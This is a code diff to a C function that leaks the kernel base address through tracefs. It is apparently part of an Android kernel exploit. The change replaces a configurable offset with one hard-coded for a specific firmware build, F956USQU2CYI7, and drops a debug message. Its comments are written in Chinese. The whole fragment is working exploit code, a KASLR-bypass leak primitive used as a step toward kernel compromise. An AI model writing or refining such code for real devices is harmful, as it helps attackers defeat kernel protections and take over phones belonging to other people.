@@ -13,9 +13,8 @@ int tracefs_leak_kernel_base(uint64_t *out) {
   if (!out) return 0;
   uint32_t event_id_want = (active_offsets && active_offsets->tracefs_event_id) ? active_offsets->tracefs_event_id : 106;
   
-  /* 优先使用 offsets.h 中配置好的偏移量 (0xdb1a0 对应 worker_thread+0xa0) */
-  uint64_t primary_off = (active_offsets && active_offsets->tracefs_caller_off) ? active_offsets->tracefs_caller_off : 0xdb1a0ULL;
-  uint64_t candidates[] = { primary_off, 0xdb1a0ULL, 0x010b3848ULL };
+  /* 精准匹配 F956USQU2CYI7 的 worker_thread+0xa0 偏移量 (0xda848) */
+  uint64_t candidates[] = { 0xda848ULL, 0xdb1a0ULL, 0x010b3848ULL };
   size_t num_candidates = sizeof(candidates) / sizeof(candidates[0]);
 
   if (!tracefs_write_str("/sys/kernel/tracing/tracing_on", "0")) return 0;
@@ -67,9 +66,6 @@ int tracefs_leak_kernel_base(uint64_t *out) {
                     found = 1;
                     break;
                   }
-                }
-                if (!found) {
-                  pr_info("tracefs seen unmatched caller=%016llx\n", (unsigned long long)caller);
                 }
               }
             }
